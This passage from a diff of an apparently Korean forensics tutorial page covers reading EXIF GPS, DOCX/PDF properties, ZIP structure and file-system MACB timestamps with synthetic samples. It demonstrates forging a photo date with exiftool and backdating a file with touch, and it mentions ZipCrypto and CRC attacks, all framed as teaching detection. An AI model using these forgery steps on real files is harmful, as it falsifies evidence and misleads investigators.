+<span class="p">print</span>(<span class="s">"JPEG(합성) 길이:"</span>, <span class="p">len</span>(jpeg), <span class="s">"바이트, APP1 길이 필드:"</span>, struct.unpack_from(<span class="s">"&gt;H"</span>, jpeg, <span class="num">4</span>)[<span class="num">0</span>])
+
+
+<span class="c"># ---- 시그니처 -&gt; 바이트 순서 -&gt; IFD 항목 순서로 읽는다</span>
+<span class="k">def</span> read_ifd(t, off):
+    n = struct.unpack_from(<span class="s">"&gt;H"</span>, t, off)[<span class="num">0</span>]
+    out = {}
+    <span class="k">for</span> i <span class="k">in</span> <span class="p">range</span>(n):
+        pos = off + <span class="num">2</span> + <span class="num">12</span> * i
+        tag, typ, cnt = struct.unpack_from(<span class="s">"&gt;HHI"</span>, t, pos)
+        size = SIZE[typ] * cnt
+        start = struct.unpack_from(<span class="s">"&gt;I"</span>, t, pos + <span class="num">8</span>)[<span class="num">0</span>] <span class="k">if</span> size &gt; <span class="num">4</span> <span class="k">else</span> pos + <span class="num">8</span>
+        raw = t[start:start + size]
+        <span class="k">if</span> typ == <span class="num">2</span>:
+            out[tag] = raw.rstrip(<span class="s">b"\0"</span>).decode()
+        <span class="k">elif</span> typ == <span class="num">4</span>:
+            out[tag] = struct.unpack(<span class="s">"&gt;I"</span>, raw)[<span class="num">0</span>]
+        <span class="k">elif</span> typ == <span class="num">5</span>:
+            p = struct.unpack(<span class="s">"&gt;%dI"</span> % (cnt * <span class="num">2</span>), raw)
+            out[tag] = [p[j] / p[j + <span class="num">1</span>] <span class="k">for</span> j <span class="k">in</span> <span class="p">range</span>(<span class="num">0</span>, <span class="p">len</span>(p), <span class="num">2</span>)]
+    <span class="k">return</span> out
+
+
+t = jpeg[jpeg.find(<span class="s">b"Exif\0\0"</span>) + <span class="num">6</span>:]
+<span class="p">print</span>(<span class="s">"바이트 순서:"</span>, {<span class="s">b"MM"</span>: <span class="s">"빅 엔디언"</span>, <span class="s">b"II"</span>: <span class="s">"리틀 엔디언"</span>}[t[:<span class="num">2</span>]])
+base = read_ifd(t, struct.unpack_from(<span class="s">"&gt;I"</span>, t, <span class="num">4</span>)[<span class="num">0</span>])
+geo = read_ifd(t, base[<span class="num">0x8825</span>])
+dms = <span class="k">lambda</span> v: v[<span class="num">0</span>] + v[<span class="num">1</span>] / <span class="num">60</span> + v[<span class="num">2</span>] / <span class="num">3600</span>
+lat = dms(geo[<span class="num">2</span>]) * (<span class="num">1</span> <span class="k">if</span> geo[<span class="num">1</span>] == <span class="s">"N"</span> <span class="k">else</span> -<span class="num">1</span>)
+lon = dms(geo[<span class="num">4</span>]) * (<span class="num">1</span> <span class="k">if</span> geo[<span class="num">3</span>] == <span class="s">"E"</span> <span class="k">else</span> -<span class="num">1</span>)
+<span class="p">print</span>(<span class="s">"제조사/모델:"</span>, base[<span class="num">0x010F</span>], base[<span class="num">0x0110</span>])
+<span class="p">print</span>(<span class="s">f"위도 {lat:.4f}, 경도 {lon:.4f}  (도분초 {geo[2]} / {geo[4]})"</span>)</pre>
+<pre class="output" data-run="false">JPEG(합성) 길이: 184 바이트, APP1 길이 필드: 178
+바이트 순서: 빅 엔디언
+제조사/모델: ExampleCam EC-100
+위도 37.5665, 경도 126.9780  (도분초 [37.0, 33.0, 59.4] / [126.0, 58.0, 40.8])</pre>
+    <p>이 코드는 한 항목이 12바이트(태그, 형식, 개수, 값 또는 값의 위치)라는 EXIF의 핵심 구조를 그대로 따릅니다. 값이 4바이트보다 크면 그 자리에는 값이 아니라 <b>값이 있는 곳의 오프셋</b>이 들어갑니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>태그(항목)</th><th>무엇을 알려 주나</th><th>분석 시 주의</th></tr>
+      <tr><td>DateTimeOriginal / CreateDate</td><td>촬영·생성 시각</td><td>기기 시계를 고치면 틀어짐. 시간대 없음</td></tr>
+      <tr><td>GPS 항목</td><td>위치, 고도, 방향, 속도, UTC 시각</td><td>실내·고속 이동에서 오차가 큼. 편집 프로그램이 지우기도 함</td></tr>
+      <tr><td>Make/Model/LensModel/SerialNumber</td><td>기기 식별</td><td>같은 기기로 찍은 사진 묶기에 유용</td></tr>
+      <tr><td>Software</td><td>마지막 저장 프로그램</td><td>편집 흔적</td></tr>
+      <tr><td>Orientation</td><td>화면 회전 정보</td><td>그림은 그대로고 이 값만 바뀌므로 눈으로 본 방향과 다를 수 있음</td></tr>
+      <tr><td>Thumbnail(IFD1)</td><td>EXIF 안의 작은 미리보기</td><td>사진을 잘라내거나 가려도 썸네일에 원본이 남은 사례가 있음. 본 사진과 비교</td></tr>
+      <tr><td>MakerNote</td><td>제조사 전용 영역</td><td>형식 비공개, 도구별 해석 차이</td></tr>
+    </table></div>
+    <div class="note"><b>SNS와 메신저는 EXIF를 지울까</b>많은 서비스가 올릴 때 좌표를 제거하지만 모두 그런 것은 아닙니다. 메신저의 "원본 전송", 메일 첨부, 클라우드 공유 링크는 원본 그대로인 경우가 많습니다. "올라간 사진에서 좌표가 나오는가"는 서비스마다 직접 확인해야 하는 사실입니다.</div>
+
+    <h3 id="metadata-office"><span class="num">3-2</span>문서 속성(DOCX·PDF)</h3>
+    <p>최신 Office 문서(<code>.docx</code>, <code>.xlsx</code>, <code>.pptx</code>)는 ZIP 안에 XML을 모아 둔 구조입니다. 메타데이터는 <code>docProps/core.xml</code>(제목·작성자·시각)과 <code>docProps/app.xml</code>(프로그램·총 편집 시간·회사)에 있습니다. 풀지 않고 바로 읽을 수 있습니다.</p>
+<pre class="code" data-run="false">$ unzip -l minutes.docx
+$ unzip -p minutes.docx docProps/core.xml
+$ exiftool -s -Title -Creator -LastModifiedBy -RevisionNumber -CreateDate -ModifyDate -Application -Company minutes.docx</pre>
+<pre class="output" data-run="false">Archive:  minutes.docx
+  Length      Date    Time    Name
+---------  ---------- -----   ----
+      412  03-14-2026 10:20   [Content_Types].xml
+      280  03-14-2026 10:20   _rels/.rels
+      218  03-14-2026 10:20   word/document.xml
+      604  03-14-2026 10:20   docProps/core.xml
+      270  03-14-2026 10:20   docProps/app.xml
+---------                     -------
+     1784                     5 files
+&lt;?xml version="1.0" encoding="UTF-8"?&gt;&lt;cp:coreProperties xmlns:cp="http://schemas.openxmlformats.org/package/2006/metadata/core-properties" xmlns:dc="http://purl.org/dc/elements/1.1/" xmlns:dcterms="http://purl.org/dc/terms/" xmlns:xsi="http://www.w3.org/2001/XMLSchema-instance"&gt;&lt;dc:title&gt;Weekly minutes&lt;/dc:title&gt;&lt;dc:creator&gt;seoyeon&lt;/dc:creator&gt;&lt;cp:lastModifiedBy&gt;minjun&lt;/cp:lastModifiedBy&gt;&lt;cp:revision&gt;7&lt;/cp:revision&gt;&lt;dcterms:created xsi:type="dcterms:W3CDTF"&gt;2026-03-10T01:00:00Z&lt;/dcterms:created&gt;&lt;dcterms:modified xsi:type="dcterms:W3CDTF"&gt;2026-03-14T01:20:00Z&lt;/dcterms:modified&gt;&lt;/cp:coreProperties&gt;Title                           : Weekly minutes
+Creator                         : seoyeon
+LastModifiedBy                  : minjun
+RevisionNumber                  : 7
+CreateDate                      : 2026:03:10 01:00:00Z
+ModifyDate                      : 2026:03:14 01:20:00Z
+Application                     : ExampleWriter
+Company                         : COMS Club</pre>
+    <p>이 문서는 서연이 2026-03-10 UTC 01:00(KST 10:00)에 만들고 민준이 2026-03-14 UTC 01:20(KST 10:20)에 마지막으로 저장했다고 말합니다. <code>revision</code>은 저장 횟수에 가깝고, <code>TotalTime</code>은 편집한 분 단위 시간(95분)입니다. 여기서 시각 뒤의 <code>Z</code>는 UTC라는 표시이므로 한국 시각은 +9시간입니다. 위 <code>unzip -l</code>의 <code>10:20</code>은 ZIP 안 파일의 MS-DOS 시각이라 시간대 정보가 없다는 점이 다릅니다(3-3).</p>
+    <p>PDF는 두 곳에 정보가 있습니다. 문서 끝 쪽 <b>Info 딕셔너리</b>(<code>/Author</code>, <code>/Creator</code>, <code>/Producer</code>, <code>/CreationDate</code>)와 XML로 된 <b>XMP</b> 패킷입니다. 날짜는 <code>D:20260310100000+09'00'</code> 같은 고유 형식입니다.</p>
+<pre class="code" data-run="false">$ exiftool -s -Title -Author -Creator -Producer -CreateDate -ModifyDate budget.pdf
+$ grep -a -o '/Author ([^)]*)' budget.pdf
+$ grep -a -c '%%EOF' budget.pdf</pre>
+<pre class="output" data-run="false">Title                           : Club budget 2026
+Author                          : seoyeon
+Creator                         : ExampleWriter 3.2
+Producer                        : ExamplePDF Lib 1.0
+CreateDate                      : 2026:03:10 10:00:00+09:00
+ModifyDate                      : 2026:03:14 10:20:00+09:00
+/Author (seoyeon)
+1</pre>
+    <p>두 번째 줄처럼 <code>grep -a</code>(바이너리도 텍스트로 취급)로도 평문 필드가 보입니다. 세 번째 줄은 파일 안의 <code>%%EOF</code> 개수입니다. PDF는 수정할 때 앞 내용을 지우지 않고 <b>뒤에 변경분만 덧붙이는 증분 저장</b>이 가능합니다. 이때 <code>%%EOF</code>가 여러 번 나오고, 앞 판본의 내용(지운 문구나 가린 글자)이 파일 안에 남아 있을 수 있습니다. 숫자가 2 이상이면 이전 판본을 의심해 볼 가치가 있습니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>형식</th><th>메타데이터 위치</th><th>같이 확인할 것</th></tr>
+      <tr><td>DOCX/XLSX/PPTX</td><td><code>docProps/core.xml</code>, <code>app.xml</code></td><td>추적 변경(<code>w:ins</code>, <code>w:del</code>), 주석, 숨김 텍스트, 삽입된 개체 경로</td></tr>
+      <tr><td>구형 DOC/XLS</td><td>OLE2 안의 <code>SummaryInformation</code> 스트림</td><td>매크로, 삭제된 텍스트가 남은 조각</td></tr>
+      <tr><td>PDF</td><td>Info 딕셔너리, XMP</td><td>증분 저장(<code>%%EOF</code> 여러 번), 첨부 파일, 작성 도구</td></tr>
+      <tr><td>이미지</td><td>EXIF, XMP, IPTC(저작권·설명)</td><td>썸네일, 편집기 흔적</td></tr>
+    </table></div>
+
+    <h3 id="metadata-zip"><span class="num">3-3</span>ZIP 구조와 압축 파일의 흔적</h3>
+    <p>ZIP은 단순한 뼈대를 가진 컨테이너라 포렌식과 CTF 모두에 자주 나옵니다. 구조는 세 부분입니다.</p>
+    <ol>
+      <li><b>로컬 파일 헤더 + 데이터</b>: 파일마다 <code>50 4B 03 04</code>로 시작하는 헤더(이름, 방식, DOS 시각, CRC32, 크기)와 압축된 내용이 이어집니다.</li>
+      <li><b>중앙 디렉터리</b>: <code>50 4B 01 02</code>로 시작하는 전체 파일 목록입니다. 압축 해제 도구는 <b>파일 끝</b>의 목록을 먼저 읽습니다.</li>
+      <li><b>EOCD(End Of Central Directory)</b>: <code>50 4B 05 06</code>으로 시작하는 22바이트에 항목 수와 중앙 디렉터리 위치, 그리고 가변 길이 <b>압축 파일 주석</b>이 붙습니다.</li>
+    </ol>
+    <p>실제 파일(<code>minutes.docx</code>)에서 항목과 끝 22바이트를 봅니다.</p>
+<pre class="code" data-run="false">$ zipinfo minutes.docx
+$ xxd -s -22 minutes.docx</pre>
+<pre class="output" data-run="false">Archive:  minutes.docx
+Zip file size: 1616 bytes, number of entries: 5
+?rw-------  2.0 unx      412 b- defN 26-Mar-14 10:20 [Content_Types].xml
+?rw-------  2.0 unx      280 b- defN 26-Mar-14 10:20 _rels/.rels
+?rw-------  2.0 unx      218 b- defN 26-Mar-14 10:20 word/document.xml
+?rw-------  2.0 unx      604 b- defN 26-Mar-14 10:20 docProps/core.xml
+?rw-------  2.0 unx      270 b- defN 26-Mar-14 10:20 docProps/app.xml
+5 files, 1784 bytes uncompressed, 1054 bytes compressed:  40.9%
+0000063a: 504b 0506 0000 0000 0500 0500 3601 0000  PK..........6...
+0000064a: 0405 0000 0000                           ......</pre>
+    <p><code>zipinfo</code>의 <code>defN</code>은 deflate 일반 압축, <code>unx</code>는 만든 OS 표시, 날짜는 <b>MS-DOS 형식</b>입니다. 이 형식은 시간대 정보가 없고 초가 2초 단위입니다(그래서 홀수 초가 없음). 만든 사람의 지역 시계를 그대로 담으므로 UTC로 해석하면 안 됩니다. 마지막 두 줄이 EOCD로, <code>504b 0506</code> 뒤에 디스크 번호, 항목 수(<code>0005</code>), 중앙 디렉터리 크기·위치, 주석 길이(<code>0000</code>)가 이어집니다. 같은 구조를 코드로 직접 읽어 봅니다.</p>
+<pre class="code"><span class="k">import</span> io
+<span class="k">import</span> struct
+<span class="k">import</span> zipfile
+<span class="k">import</span> zlib
+
+<span class="c"># 합성 ZIP 만들기: 파일 2개 + 압축 파일 주석</span>
+buf = io.BytesIO()
+<span class="k">with</span> zipfile.ZipFile(buf, <span class="s">"w"</span>) <span class="k">as</span> z:
+    <span class="k">for</span> name, when, text <span class="k">in</span> [(<span class="s">"notes/plan.txt"</span>, (<span class="num">2026</span>, <span class="num">3</span>, <span class="num">14</span>, <span class="num">10</span>, <span class="num">20</span>, <span class="num">30</span>), <span class="s">"club trip plan\n"</span> * <span class="num">8</span>),
+                             (<span class="s">"notes/pw.txt"</span>, (<span class="num">2026</span>, <span class="num">3</span>, <span class="num">12</span>, <span class="num">22</span>, <span class="num">5</span>, <span class="num">8</span>), <span class="s">"temp password: not-a-real-secret\n"</span>)]:
+        info = zipfile.ZipInfo(name, when)
+        info.compress_type = zipfile.ZIP_DEFLATED
+        z.writestr(info, text)
+    z.comment = <span class="s">b"packed by minjun"</span>
+data = buf.getvalue()
+<span class="p">print</span>(<span class="s">"처음 4바이트:"</span>, data[:<span class="num">4</span>].<span class="p">hex</span>(<span class="s">" "</span>), <span class="s">"-&gt; PK 03 04 (로컬 파일 헤더)"</span>)
+
+
+<span class="k">def</span> dos(date, time):                                     <span class="c"># MS-DOS 날짜/시간: 시간대 정보가 없다</span>
+    <span class="k">return</span> (<span class="s">f"{1980 + (date &gt;&gt; 9)}-{(date &gt;&gt; 5) &amp; 15:02d}-{date &amp; 31:02d} "</span>
+            <span class="s">f"{time &gt;&gt; 11:02d}:{(time &gt;&gt; 5) &amp; 63:02d}:{(time &amp; 31) * 2:02d}"</span>)
+
+
+<span class="c"># 로컬 파일 헤더를 순서대로 읽는다 (파일 내용 바로 앞에 붙어 있다)</span>
+pos = <span class="num">0</span>
+<span class="k">while</span> data[pos:pos + <span class="num">4</span>] == <span class="s">b"PK\x03\x04"</span>:
+    ver, flag, method, t, d, crc, csize, usize, nlen, xlen = struct.unpack_from(<span class="s">"&lt;HHHHHIIIHH"</span>, data, pos + <span class="num">4</span>)
+    name = data[pos + <span class="num">30</span>:pos + <span class="num">30</span> + nlen].decode()
+    body = data[pos + <span class="num">30</span> + nlen + xlen:pos + <span class="num">30</span> + nlen + xlen + csize]
+    ok = zlib.crc32(zlib.decompress(body, -<span class="num">15</span>)) == crc
+    <span class="p">print</span>(<span class="s">f"{name:15s} 방식 {method}(8=deflate) {dos(d, t)} 크기 {csize}-&gt;{usize} CRC 일치 {ok} 암호화 {bool(flag &amp; 1)}"</span>)
+    pos += <span class="num">30</span> + nlen + xlen + csize
+
+<span class="c"># 끝의 EOCD(End Of Central Directory): 마지막 22바이트 + 주석</span>
+eocd = data.rfind(<span class="s">b"PK\x05\x06"</span>)
+_, _, _, n_disk, n_all, cd_size, cd_off, clen = struct.unpack_from(<span class="s">"&lt;4sHHHHIIH"</span>, data, eocd)
+<span class="p">print</span>(<span class="s">f"EOCD 위치 {eocd}, 항목 {n_all}개, 중앙 디렉터리 오프셋 {cd_off}, 주석 \"{data[eocd + 22:eocd + 22 + clen].decode()}\""</span>)</pre>
+<pre class="output" data-run="false">처음 4바이트: 50 4b 03 04 -&gt; PK 03 04 (로컬 파일 헤더)
+notes/plan.txt  방식 8(8=deflate) 2026-03-14 10:20:30 크기 20-&gt;120 CRC 일치 True 암호화 False
+notes/pw.txt    방식 8(8=deflate) 2026-03-12 22:05:08 크기 35-&gt;33 CRC 일치 True 암호화 False
+EOCD 위치 259, 항목 2개, 중앙 디렉터리 오프셋 141, 주석 "packed by minjun"</pre>
+    <p>ZIP 분석에서 알아 둘 사실들입니다.</p>
+    <ul>
+      <li><b>이름은 암호화되지 않습니다</b>. 비밀번호를 건 ZIP도 파일 이름·크기·시각은 그대로 보여서 "어떤 파일이 들어 있는지"는 알 수 있습니다. (7z에서 헤더 암호화를 켜면 이름까지 숨겨집니다.)</li>
+      <li><b>전통 암호화(ZipCrypto)는 약합니다</b>. 압축 안의 일부 내용을 알면(예: 같은 파일의 PNG 시그니처 12바이트 이상) 비밀번호 없이 내용을 풀 수 있는 알려진 평문 공격이 있습니다. AES 암호화(WinZip AES)는 이 공격이 통하지 않습니다.</li>
+      <li><b>CRC32는 작은 파일 내용의 단서</b>입니다. 파일이 아주 작고 가능한 문자가 제한되면 CRC가 같은 문자열을 전수로 찾아 내용을 복원할 수 있습니다(CTF의 단골 유형).</li>
+      <li><b>주석과 추가 필드</b>: 주석(<code>packed by …</code>), Info-ZIP의 확장 시각 필드(<code>UT</code>, UTC 기준 Unix 시각)처럼 이름·크기 외의 정보가 남을 수 있습니다.</li>
+      <li><b>끝에서부터 읽기</b>: 파일 앞에 다른 데이터가 붙어도(JPEG+ZIP) 끝의 EOCD만 맞으면 열립니다(8장).</li>
+    </ul>
+
+    <h3 id="metadata-limit"><span class="num">3-4</span>메타데이터의 한계와 위조</h3>
+    <p>메타데이터는 <b>파일 안의 글자일 뿐</b>이라 쓰기 도구만 있으면 누구나 바꿉니다. <code>exiftool -DateTimeOriginal="2020:01:01 00:00:00" photo.jpg</code> 한 줄이면 촬영 날짜가 바뀝니다. 그래서 다음 순서로 신뢰도를 판단합니다.</p>
+    <ol>
+      <li><b>내부 교차 확인</b>: EXIF 시각과 GPS UTC 시각, 파일 시스템 시각, 압축 파일 안 시각이 서로 맞는가?</li>
+      <li><b>외부 교차 확인</b>: 서버 로그, 메시지 전송 시각, 클라우드 업로드 기록과 맞는가?</li>
+      <li><b>도구 흔적</b>: <code>Software</code>가 편집기로 바뀌었는가? 썸네일과 본 사진이 다른가? 같은 사진의 두 사본에서 메타데이터가 다른가?</li>
+      <li><b>없다는 것도 정보</b>: 카메라 사진인데 EXIF가 하나도 없다면 지운 흔적일 수 있습니다. 단, SNS를 거치면 정상적으로 사라집니다.</li>
+    </ol>
+    <p><b>자주 하는 실수</b></p>
+    <ul>
+      <li>EXIF 시각을 곧바로 KST로 읽는다 → 기기 시계와 시간대 설정에 따라 다릅니다. 시간대 표기가 없으면 "알 수 없음"으로 적습니다.</li>
+      <li>GPS 좌표를 위치의 증명으로 단정한다 → 오차와 위조 가능성이 있으므로 "이 위치에서 찍혔다고 기록되어 있다"로 씁니다.</li>
+      <li>도구가 보여 준 값만 믿고 원본 바이트를 안 본다 → <code>exiftool</code>이 못 읽는 영역이 있어도 해석이 틀리지 않았는지 직접 확인합니다.</li>
+      <li>DOS 시각을 UTC로 바꾼다 → 시간대 정보 자체가 없습니다.</li>
+    </ul>
+    <p><a href="/study/ctf?category=FORENSICS">관련 CTF 포렌식 문제에서 가상 자료 분석하기</a></p>
+
+    <div class="quiz">
+      <h4>✅ 확인 문제</h4>
+      <details><summary>Q1. EXIF의 GPS 위도가 <code>[37, 33, 59.4]</code>, 참조 값이 <code>N</code>입니다. 십진수 위도는?</summary><span class="ans">약 37.5665</span> — 37 + 33/60 + 59.4/3600입니다. 참조 값이 <code>S</code>였다면 음수로 바꿉니다.</details>
+      <details><summary>Q2. docx의 <code>core.xml</code>에 <code>modified</code>가 <code>2026-03-14T01:20:00Z</code>로 적혀 있습니다. 한국 시각으로는?</summary><span class="ans">2026-03-14 10:20 (KST)</span> — <code>Z</code>는 UTC이고 KST는 UTC+9입니다.</details>
+      <details><summary>Q3. 비밀번호를 건 ZIP인데도 파일 이름과 크기가 보입니다. 이상한 일인가요?</summary><span class="ans">아니오, 정상입니다</span> — ZIP 전통 암호화는 내용만 암호화하고 이름·크기·시각은 헤더에 평문으로 남깁니다.</details>
+      <details><summary>Q4. 카메라 원본이라는 사진의 EXIF <code>Software</code>가 편집 프로그램 이름입니다. 무엇을 의심해야 하나요?</summary><span class="ans">편집 후 다시 저장한 사본일 가능성</span> — 원본이 아니라는 단서일 뿐 조작의 증거는 아니므로 썸네일, 다른 사본, 외부 기록과 비교합니다.</details>
+    </div>
+    <div class="tip"><b>🧩 3장 미니 과제</b>① 휴대폰으로 찍은 사진(본인 것)을 사본으로 만들어 <code>exiftool</code>로 어떤 항목이 들어 있는지 세어 보고, <code>-all= -o</code>로 지운 사본과 크기·항목을 비교하세요. ② 빈 문서를 하나 만들고 저장 → 이름 바꾸기 → 다른 계정으로 저장해 보면서 <code>core.xml</code>의 <code>lastModifiedBy</code>와 <code>revision</code>이 어떻게 변하는지 기록합니다. ③ <a href="/study/ctf?category=FORENSICS">FORENSICS 분야의 CTF 문제</a> 중 메타데이터 유형을 하나 골라, 어떤 도구로 어떤 필드를 읽었는지 명령어와 함께 적습니다.</div>
+    <label class="done-check"><input type="checkbox" data-done="metadata"> 3장 완료</label>
+  </section>
+  <section class="part" id="timeline" data-part="timeline">
+    <h2>4. 파일 시스템과 타임라인</h2>
+    <p class="lead">포렌식 분석의 뼈대는 <b>시간 순서</b>입니다. 파일마다 남은 네 가지 시각(M·A·C·B)을 한 줄로 세우면 "무엇이 먼저 일어났고, 무엇이 그 뒤를 따랐는가"가 드러납니다.</p>
+    <p>디스크는 파일 내용 말고도 <b>파일 시스템</b>이라는 장부를 갖고 있습니다. 어떤 이름의 파일이 어느 위치에 있고, 크기가 얼마고, 언제 만들어지고 바뀌었는지 적힌 장부입니다. 이 장부의 시각들과 삭제 흔적이 타임라인의 재료입니다. 이 장의 예시는 합성 자료와 이 환경에서 실제로 실행한 명령입니다.</p>
+
+    <h3 id="timeline-mac"><span class="num">4-1</span>MACB 시간과 파일 시스템별 차이</h3>
+    <p>파일 하나에는 보통 네 가지 시각이 붙고, 머리글자를 따서 <b>MACB</b>라고 부릅니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>글자</th><th>이름</th><th>언제 바뀌나</th><th>흔한 오해</th></tr>
+      <tr><td><b>M</b></td><td>Modified (mtime)</td><td>파일 <b>내용</b>이 바뀔 때</td><td>"이름 바꾸기·권한 변경"으로는 안 바뀜</td></tr>
+      <tr><td><b>A</b></td><td>Accessed (atime)</td><td>파일을 <b>읽을</b> 때</td><td>성능 때문에 갱신을 줄이는 설정이 기본인 시스템이 많음</td></tr>
+      <tr><td><b>C</b></td><td>Changed (ctime)</td><td>inode(파일 정보)가 바뀔 때: 내용, 이름·위치, 권한, 소유자</td><td><b>"생성 시각"이 아님.</b> 유닉스의 C는 changed입니다</td></tr>
+      <tr><td><b>B</b></td><td>Born / Birth / Created (crtime)</td><td>파일이 이 파일 시스템에 <b>만들어질 때</b></td><td>복사하면 새로 생김(수정 시각만 보존되는 경우가 흔함)</td></tr>
+    </table></div>
+    <p>중요한 규칙 하나는 <b>mtime·atime은 프로그램이 마음대로 설정할 수 있지만, ctime은 운영체제가 항상 "지금"으로 기록한다</b>는 점입니다. 아래는 이 환경에서 합성 파일 <code>budget.pdf</code>의 시각을 확인한 뒤, 복사본의 수정 시각을 2020년으로 되돌려 보는 실험입니다. (macOS의 <code>stat -f</code> 형식입니다. 리눅스에서는 <code>stat -c '%w | %y | %x | %z' 파일</code>이 생성·수정·접근·변경 순입니다.)</p>
+<pre class="code" data-run="false">$ stat -f 'birth  =%SB%nmodify =%Sm%naccess =%Sa%nchange =%Sc' -t '%Y-%m-%d %H:%M:%S' budget.pdf
+$ cp budget.pdf budget_copy.pdf
+$ touch -t 202001010000 budget_copy.pdf
+$ stat -f 'modify =%Sm  change =%Sc' -t '%Y-%m-%d %H:%M:%S' budget_copy.pdf</pre>
+<pre class="output" data-run="false">birth  =2026-03-14 10:20:31
+modify =2026-03-14 10:20:31
+access =2026-03-14 10:20:31
+change =2026-12-07 14:55:03
+modify =2020-01-01 00:00:00  change =2026-12-07 14:55:04</pre>
+    <p>원본(<code>budget.pdf</code>)은 내가 M·A를 2026-03-14 10:20:31로 맞춰 두었는데, 그렇게 맞춘 작업을 한 순간이 <code>change</code>(ctime)에 그대로 남았습니다(이 출력을 만든 시각). 복사본도 <code>touch -t</code>로 수정 시각을 2020-01-01로 돌렸지만 <code>change</code>는 방금 시각입니다. <b>"수정 시각은 과거인데 ctime은 최근"</b>인 파일은 시각을 되돌렸을 가능성이 있다는 단서입니다. (macOS에서는 수정 시각을 생성 시각보다 과거로 바꾸면 birth 값도 따라 내려가는 동작이 관찰되어, 위 <code>birth</code>가 수정 시각과 같게 보입니다. 파일 시스템 구현에 따라 B는 더 쉽게 믿기 어려운 값입니다.)</p>
+    <p>파일 시스템마다 시각의 정밀도와 기준이 다릅니다. 같은 파일이라도 USB(FAT)에서 복사하느냐 NTFS에서 복사하느냐에 따라 시각이 이렇게 달라집니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>파일 시스템</th><th>저장되는 시각</th><th>정밀도</th><th>시간대·기준</th></tr>
+      <tr><td>FAT32 (USB·SD)</td><td>생성, 수정, 접근(날짜만)</td><td>수정 2초, 생성 10ms, 접근 1일</td><td><b>로컬 시각</b>(시간대 정보 없음)</td></tr>
+      <tr><td>NTFS (윈도)</td><td>생성, 수정, MFT 수정(C), 접근. 각각 $STANDARD_INFORMATION와 $FILE_NAME에 하나씩</td><td>100나노초(FILETIME)</td><td>UTC (1601-01-01 기준)</td></tr>
+      <tr><td>ext4 (리눅스)</td><td>atime, mtime, ctime, crtime(생성, 256바이트 inode)</td><td>나노초 (ext3는 초)</td><td>UTC 유닉스 시각(1970-01-01 기준)</td></tr>
+      <tr><td>APFS (macOS·iOS)</td><td>생성, 수정, 속성 변경, 접근</td><td>나노초</td><td>UTC 유닉스 시각</td></tr>
+    </table></div>
+    <div class="warn"><b>atime을 믿기 전에</b>리눅스 기본 마운트 옵션 <code>relatime</code>은 "접근 시각이 수정·변경 시각보다 옛날이거나 24시간이 지났을 때만" atime을 갱신합니다. 윈도 NTFS도 마지막 접근 시각 갱신을 기본적으로 줄입니다. atime이 오래전이라고 해서 "그 뒤로 안 읽었다"고 단정할 수 없고, 반대로 백신 검사나 백업이 파일을 읽어 atime을 흔들 수도 있습니다.</div>
+
+    <h3 id="timeline-deleted"><span class="num">4-2</span>삭제된 파일은 어디에 남을까</h3>
+    <p>파일을 삭제해도 대부분의 파일 시스템은 <b>데이터 블록을 즉시 지우지 않고</b> 목록 쪽 표시만 바꿉니다. 그 자리는 "사용 가능"으로 바뀌어 나중에 새 파일이 덮어쓸 때까지 내용이 남습니다. 어디에 무엇이 남는지는 파일 시스템마다 다릅니다.</p>
+    <div class="table-wrap"><table class="ref">
+      <tr><th>파일 시스템</th><th>삭제하면</th><th>남는 단서</th></tr>
+      <tr><td>FAT</td><td>디렉터리 항목의 <b>첫 글자를 <code>E5</code>로 바꿈</b></td><td>크기, 시작 클러스터, 시각, 이름 대부분(첫 글자 제외). FAT 표가 지워져 조각난 파일은 이어 붙이기가 어려움</td></tr>
+      <tr><td>NTFS</td><td>MFT 기록의 "사용 중" 표시를 끄고 클러스터를 비움 처리</td><td>MFT 기록(이름·시각·데이터 위치)이 다시 쓰이기 전까지, $UsnJrnl(변경 일지)·$LogFile에 이름과 사유</td></tr>
+      <tr><td>ext3/ext4</td><td>inode에 삭제 시각(dtime)을 쓰고 블록 위치 정보를 정리</td><td>데이터 블록은 남지만 어디인지 알기 어려움. 저널(journal)과 카빙(2장)을 함께 사용</td></tr>
+      <tr><td>APFS</td><td>스냅숏이 없으면 공간 회수</td><td>타임머신·로컬 스냅숏에 이전 상태가 남을 수 있음</td></tr>
+      <tr><td>SSD</td><td>TRIM 명령으로 블록을 회수</td><td>회수된 블록은 읽으면 0이 나오는 경우가 많아 HDD보다 복구율이 낮음</td></tr>
+    </table></div>
+    <p>FAT은 구조가 단순해서 "삭제"가 눈에 보입니다. 32바이트짜리 디렉터리 항목을 직접 만들어 첫 바이트를 <code>E5</code>로 바꿔 보고, 남는 정보를 읽는 코드입니다.</p>
+<pre class="code"><span class="k">import</span> struct
+
+LABEL = <span class="s">"{:02d}:{:02d}:{:02d}"</span>
+
+
+<span class="k">def</span> dos_dt(date, time):
+    <span class="k">return</span> (<span class="s">f"{1980 + (date &gt;&gt; 9)}-{(date &gt;&gt; 5) &amp; 15:02d}-{date &amp; 31:02d} "</span>
+            + LABEL.<span class="p">format</span>(time &gt;&gt; <span class="num">11</span>, (time &gt;&gt; <span class="num">5</span>) &amp; <span class="num">63</span>, (time &amp; <span class="num">31</span>) * <span class="num">2</span>))
+
+
+<span class="k">def</span> entry(name83, attr, cluster, size, date, time):
+    <span class="c"># FAT 디렉터리 항목 32바이트: 이름 11 | 속성 1 | 예약 1 | 생성(10ms) 1 | 생성시각 2 | 생성일 2 | 접근일 2 |</span>
+    <span class="c">#                            클러스터 상위 2 | 수정시각 2 | 수정일 2 | 클러스터 하위 2 | 크기 4</span>
+    <span class="k">return</span> struct.pack(<span class="s">"&lt;11sBBBHHHHHHHI"</span>, name83, attr, <span class="num">0</span>, <span class="num">0</span>, time, date, date, cluster &gt;&gt; <span class="num">16</span>,
+                       time, date, cluster &amp; <span class="num">0xFFFF</span>, size)
+
+
+date = ((<span class="num">2026</span> - <span class="num">1980</span>) &lt;&lt; <span class="num">9</span>) | (<span class="num">3</span> &lt;&lt; <span class="num">5</span>) | <span class="num">14</span>
+time = (<span class="num">10</span> &lt;&lt; <span class="num">11</span>) | (<span class="num">20</span> &lt;&lt; <span class="num">5</span>) | (<span class="num">30</span> // <span class="num">2</span>)
+live = entry(<span class="s">b"REPORT  TXT"</span>, <span class="num">0x20</span>, <span class="num">5</span>, <span class="num">1234</span>, date, time)
